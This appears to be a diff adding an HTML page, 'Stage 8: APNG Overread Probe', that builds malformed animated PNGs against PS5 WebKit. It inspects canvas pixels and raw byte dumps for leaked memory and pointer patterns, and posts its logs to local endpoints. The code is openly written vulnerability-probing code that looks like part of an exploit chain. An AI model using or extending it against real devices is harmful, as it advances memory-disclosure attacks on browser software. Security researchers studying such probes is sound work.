@@ -1,0 +1,380 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S8A</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px;font-size:12px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<pre id="o"></pre>
+<script>
+var O=document.getElementById("o");
+function L(s){O.textContent+=s+"\n";try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s+'"}');}catch(e){}}
+
+function hexbytes(u8,off,len){var h="";for(var i=0;i<len;i++)h+=("0"+u8[off+i].toString(16)).slice(-2)+" ";return h;}
+
+// PNG chunk helper
+function crc32(data) {
+  var table = [];
+  for (var n = 0; n < 256; n++) {
+    var c = n;
+    for (var k = 0; k < 8; k++) c = (c & 1) ? (0xEDB88320 ^ (c >>> 1)) : (c >>> 1);
+    table[n] = c;
+  }
+  var crc = 0xFFFFFFFF;
+  for (var i = 0; i < data.length; i++) crc = table[(crc ^ data[i]) & 0xFF] ^ (crc >>> 8);
+  return (crc ^ 0xFFFFFFFF) >>> 0;
+}
+
+function makeChunk(type, data) {
+  var len = data.length;
+  var typeBytes = [];
+  for (var i = 0; i < 4; i++) typeBytes.push(type.charCodeAt(i));
+  var crcData = new Uint8Array(4 + len);
+  for (var i = 0; i < 4; i++) crcData[i] = typeBytes[i];
+  for (var i = 0; i < len; i++) crcData[4 + i] = data[i];
+  var c = crc32(crcData);
+
+  var chunk = new Uint8Array(12 + len);
+  // length (4 bytes big-endian)
+  chunk[0] = (len >> 24) & 0xFF;
+  chunk[1] = (len >> 16) & 0xFF;
+  chunk[2] = (len >> 8) & 0xFF;
+  chunk[3] = len & 0xFF;
+  // type
+  for (var i = 0; i < 4; i++) chunk[4 + i] = typeBytes[i];
+  // data
+  for (var i = 0; i < len; i++) chunk[8 + i] = data[i];
+  // crc
+  chunk[8 + len] = (c >> 24) & 0xFF;
+  chunk[9 + len] = (c >> 16) & 0xFF;
+  chunk[10 + len] = (c >> 8) & 0xFF;
+  chunk[11 + len] = c & 0xFF;
+  return chunk;
+}
+
+function u32be(v) { return [(v>>24)&0xFF, (v>>16)&0xFF, (v>>8)&0xFF, v&0xFF]; }
+function u16be(v) { return [(v>>8)&0xFF, v&0xFF]; }
+
+// Minimal deflate stored block for raw data
+function deflateStored(rawData) {
+  var len = rawData.length;
+  // zlib header: 0x78 0x01 (deflate, no dict, low compression)
+  // stored block: 0x01 (final, type 0), len LE, ~len LE, data
+  // adler32
+  var a = 1, b = 0;
+  for (var i = 0; i < len; i++) { a = (a + rawData[i]) % 65521; b = (b + a) % 65521; }
+  var adler = ((b << 16) | a) >>> 0;
+
+  var out = new Uint8Array(2 + 5 + len + 4);
+  out[0] = 0x78; out[1] = 0x01;
+  out[2] = 0x01; // final stored block
+  out[3] = len & 0xFF; out[4] = (len >> 8) & 0xFF;
+  out[5] = (~len) & 0xFF; out[6] = ((~len) >> 8) & 0xFF;
+  for (var i = 0; i < len; i++) out[7 + i] = rawData[i];
+  out[7 + len] = (adler >> 24) & 0xFF;
+  out[8 + len] = (adler >> 16) & 0xFF;
+  out[9 + len] = (adler >> 8) & 0xFF;
+  out[10 + len] = adler & 0xFF;
+  return out;
+}
+
+// Build a valid APNG with 2 frames, then test with malformed variants
+function buildAPNG(width, height, variant) {
+  var sig = new Uint8Array([137, 80, 78, 71, 13, 10, 26, 10]);
+
+  // IHDR
+  var ihdrData = new Uint8Array([
+    ...u32be(width), ...u32be(height),
+    8,    // bit depth
+    6,    // color type RGBA
+    0,    // compression
+    0,    // filter
+    0     // interlace
+  ]);
+  var ihdr = makeChunk("IHDR", ihdrData);
+
+  // acTL - animation control
+  var actlData = new Uint8Array([
+    ...u32be(2),  // num_frames
+    ...u32be(0)   // num_plays (infinite)
+  ]);
+  var actl = makeChunk("acTL", actlData);
+
+  // Frame 1: fcTL + IDAT
+  var seqNum = 0;
+  var fctl1Data = new Uint8Array([
+    ...u32be(seqNum++), // sequence_number
+    ...u32be(width),    // width
+    ...u32be(height),   // height
+    ...u32be(0),        // x_offset
+    ...u32be(0),        // y_offset
+    ...u16be(1),        // delay_num
+    ...u16be(10),       // delay_den
+    0,                  // dispose_op: none
+    0                   // blend_op: source
+  ]);
+  var fctl1 = makeChunk("fcTL", fctl1Data);
+
+  // Frame 1 pixel data: all red
+  var rowBytes = 1 + width * 4; // filter byte + RGBA per pixel
+  var rawPixels1 = new Uint8Array(height * rowBytes);
+  for (var y = 0; y < height; y++) {
+    rawPixels1[y * rowBytes] = 0; // filter: none
+    for (var x = 0; x < width; x++) {
+      var off = y * rowBytes + 1 + x * 4;
+      rawPixels1[off] = 0xFF;     // R
+      rawPixels1[off + 1] = 0x00; // G
+      rawPixels1[off + 2] = 0x00; // B
+      rawPixels1[off + 3] = 0xFF; // A
+    }
+  }
+  var compressed1 = deflateStored(rawPixels1);
+  var idat = makeChunk("IDAT", compressed1);
+
+  // Frame 2: fcTL + fdAT
+  var fctl2Width = width, fctl2Height = height;
+  var fctl2X = 0, fctl2Y = 0;
+
+  if (variant === "oversized") {
+    // Frame 2 claims to be larger than IHDR
+    fctl2Width = width * 4;
+    fctl2Height = height * 4;
+  } else if (variant === "offset") {
+    // Frame 2 has offset that goes beyond IHDR bounds
+    fctl2X = width;
+    fctl2Y = height;
+  }
+
+  var fctl2Data = new Uint8Array([
+    ...u32be(seqNum++),
+    ...u32be(fctl2Width),
+    ...u32be(fctl2Height),
+    ...u32be(fctl2X),
+    ...u32be(fctl2Y),
+    ...u16be(1),
+    ...u16be(10),
+    0, 0
+  ]);
+  var fctl2 = makeChunk("fcTL", fctl2Data);
+
+  // Frame 2 pixel data
+  var rawPixels2;
+  if (variant === "truncated") {
+    // Intentionally short data - only 1 row for multi-row frame
+    rawPixels2 = new Uint8Array(rowBytes);
+    rawPixels2[0] = 0;
+    for (var x = 0; x < width; x++) {
+      rawPixels2[1 + x * 4] = 0x00;
+      rawPixels2[1 + x * 4 + 1] = 0xFF;
+      rawPixels2[1 + x * 4 + 2] = 0x00;
+      rawPixels2[1 + x * 4 + 3] = 0xFF;
+    }
+  } else if (variant === "oversized") {
+    // Normal amount of data for original size
+    rawPixels2 = new Uint8Array(height * rowBytes);
+    for (var y = 0; y < height; y++) {
+      rawPixels2[y * rowBytes] = 0;
+      for (var x = 0; x < width; x++) {
+        rawPixels2[y * rowBytes + 1 + x * 4] = 0x00;
+        rawPixels2[y * rowBytes + 1 + x * 4 + 1] = 0x00;
+        rawPixels2[y * rowBytes + 1 + x * 4 + 2] = 0xFF;
+        rawPixels2[y * rowBytes + 1 + x * 4 + 3] = 0xFF;
+      }
+    }
+  } else {
+    // Normal frame 2 data (green)
+    rawPixels2 = new Uint8Array(height * rowBytes);
+    for (var y = 0; y < height; y++) {
+      rawPixels2[y * rowBytes] = 0;
+      for (var x = 0; x < width; x++) {
+        rawPixels2[y * rowBytes + 1 + x * 4] = 0x00;
+        rawPixels2[y * rowBytes + 1 + x * 4 + 1] = 0xFF;
+        rawPixels2[y * rowBytes + 1 + x * 4 + 2] = 0x00;
+        rawPixels2[y * rowBytes + 1 + x * 4 + 3] = 0xFF;
+      }
+    }
+  }
+
+  var compressed2 = deflateStored(rawPixels2);
+  var fdatPayload = new Uint8Array(4 + compressed2.length);
+  fdatPayload[0] = (seqNum >> 24) & 0xFF;
+  fdatPayload[1] = (seqNum >> 16) & 0xFF;
+  fdatPayload[2] = (seqNum >> 8) & 0xFF;
+  fdatPayload[3] = seqNum & 0xFF;
+  seqNum++;
+  for (var i = 0; i < compressed2.length; i++) fdatPayload[4 + i] = compressed2[i];
+  var fdat = makeChunk("fdAT", fdatPayload);
+
+  // IEND
+  var iend = makeChunk("IEND", new Uint8Array(0));
+
+  // Concatenate all
+  var totalLen = sig.length + ihdr.length + actl.length + fctl1.length + idat.length + fctl2.length + fdat.length + iend.length;
+  var png = new Uint8Array(totalLen);
+  var pos = 0;
+  function append(arr) { for (var i = 0; i < arr.length; i++) png[pos++] = arr[i]; }
+  append(sig); append(ihdr); append(actl); append(fctl1); append(idat);
+  append(fctl2); append(fdat); append(iend);
+
+  return png;
+}
+
+function testAPNG(name, pngData, width, height, callback) {
+  var blob = new Blob([pngData], {type: 'image/png'});
+  var url = URL.createObjectURL(blob);
+  var img = new Image();
+
+  img.onload = function() {
+    L("  " + name + ": loaded " + img.width + "x" + img.height);
+
+    var c = document.createElement("canvas");
+    // Use larger canvas to catch overread
+    c.width = Math.max(width * 4, 32);
+    c.height = Math.max(height * 4, 32);
+    var ctx = c.getContext("2d");
+
+    // Fill with known pattern first
+    ctx.fillStyle = "#000";
+    ctx.fillRect(0, 0, c.width, c.height);
+
+    // Draw the APNG
+    ctx.drawImage(img, 0, 0);
+
+    // Read ALL pixels (larger than image to catch overread)
+    var pix = ctx.getImageData(0, 0, c.width, c.height);
+    var data = pix.data;
+
+    // Scan for non-black, non-expected pixels
+    var unexpected = 0;
+    var samples = [];
+    for (var y = 0; y < c.height; y++) {
+      for (var x = 0; x < c.width; x++) {
+        var off = (y * c.width + x) * 4;
+        var r = data[off], g = data[off+1], b = data[off+2], a = data[off+3];
+
+        // Expected: red (FF,00,00,FF) in image area, black (00,00,00,FF/00) outside
+        var inImage = (x < width && y < height);
+        var isRed = (r === 0xFF && g === 0 && b === 0 && a === 0xFF);
+        var isGreen = (r === 0 && g === 0xFF && b === 0 && a === 0xFF);
+        var isBlue = (r === 0 && g === 0 && b === 0xFF && a === 0xFF);
+        var isBlack = (r === 0 && g === 0 && b === 0);
+        var isExpected = isRed || isGreen || isBlue || isBlack;
+
+        if (!isExpected && a > 0) {
+          unexpected++;
+          if (samples.length < 5) {
+            samples.push("(" + x + "," + y + ")=rgba(" + r + "," + g + "," + b + "," + a + ")");
+          }
+        }
+      }
+    }
+
+    if (unexpected > 0) {
+      L("  [!] " + unexpected + " UNEXPECTED PIXELS!");
+      for (var i = 0; i < samples.length; i++) L("    " + samples[i]);
+    } else {
+      L("  No unexpected pixels");
+    }
+
+    // Also dump raw pixel bytes from image area in hex to look for pointer patterns
+    var rawDump = "";
+    for (var i = 0; i < Math.min(64, data.length); i++) {
+      rawDump += ("0" + data[i].toString(16)).slice(-2) + " ";
+      if ((i + 1) % 16 === 0) rawDump += "\n    ";
+    }
+    L("  Raw[0:64]: " + rawDump);
+
+    URL.revokeObjectURL(url);
+    callback();
+  };
+
+  img.onerror = function() {
+    L("  " + name + ": LOAD FAILED (decoder rejected)");
+    URL.revokeObjectURL(url);
+    callback();
+  };
+
+  img.src = url;
+}
+
+function go() {
+  document.getElementById("b").style.display = "none";
+  L("=== Stage 8: APNG Overread Probe ===");
+  L("Testing malformed APNG variants on PS5 WebKit");
+  L("");
+
+  var W = 4, H = 4;
+
+  // Test 1: Valid APNG (baseline)
+  L("--- Test 1: Valid APNG baseline ---");
+  var validPNG = buildAPNG(W, H, "normal");
+  L("  Built " + validPNG.length + " bytes");
+
+  testAPNG("valid", validPNG, W, H, function() {
+    L("");
+    L("--- Test 2: Truncated frame data ---");
+    var truncPNG = buildAPNG(W, H, "truncated");
+    L("  Built " + truncPNG.length + " bytes");
+
+    testAPNG("truncated", truncPNG, W, H, function() {
+      L("");
+      L("--- Test 3: Oversized fcTL ---");
+      var overPNG = buildAPNG(W, H, "oversized");
+      L("  Built " + overPNG.length + " bytes");
+
+      testAPNG("oversized", overPNG, W, H, function() {
+        L("");
+        L("--- Test 4: Offset beyond bounds ---");
+        var offPNG = buildAPNG(W, H, "offset");
+        L("  Built " + offPNG.length + " bytes");
+
+        testAPNG("offset", offPNG, W, H, function() {
+          L("");
+          L("--- Test 5: Large image APNG ---");
+          // Larger image = bigger heap alloc = more chance of overread
+          var bigPNG = buildAPNG(64, 64, "truncated");
+          L("  Built " + bigPNG.length + " bytes");
+
+          testAPNG("big-trunc", bigPNG, 64, 64, function() {
+            L("");
+            L("--- Test 6: createImageBitmap APNG ---");
+            // Try createImageBitmap path — may decode differently
+            try {
+              var blob6 = new Blob([buildAPNG(W, H, "truncated")], {type:'image/png'});
+              createImageBitmap(blob6).then(function(bmp) {
+                L("  createImageBitmap: " + bmp.width + "x" + bmp.height);
+                var c6 = document.createElement("canvas");
+                c6.width = 32; c6.height = 32;
+                var ctx6 = c6.getContext("2d");
+                ctx6.fillStyle = "#000";
+                ctx6.fillRect(0, 0, 32, 32);
+                ctx6.drawImage(bmp, 0, 0);
+                var px6 = ctx6.getImageData(0, 0, 32, 32);
+                var unexp6 = 0;
+                for (var i = 0; i < px6.data.length; i += 4) {
+                  var r = px6.data[i], g = px6.data[i+1], b = px6.data[i+2];
+                  if (!(r === 0xFF && g === 0 && b === 0) && !(r === 0 && g === 0xFF && b === 0) &&
+                      !(r === 0 && g === 0 && b === 0xFF) && !(r === 0 && g === 0 && b === 0)) {
+                    unexp6++;
+                  }
+                }
+                L("  Unexpected pixels: " + unexp6);
+                finish();
+              }).catch(function(e) {
+                L("  createImageBitmap failed: " + e.message);
+                finish();
+              });
+            } catch(e) { L("  " + e.message); finish(); }
+          });
+        });
+      });
+    });
+  });
+}
+
+function finish() {
+  L("");
+  L("=== APNG Probe DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send(JSON.stringify({type:"s8-apng"}));}catch(e){}
+}
+</script>
+</body>
+</html>
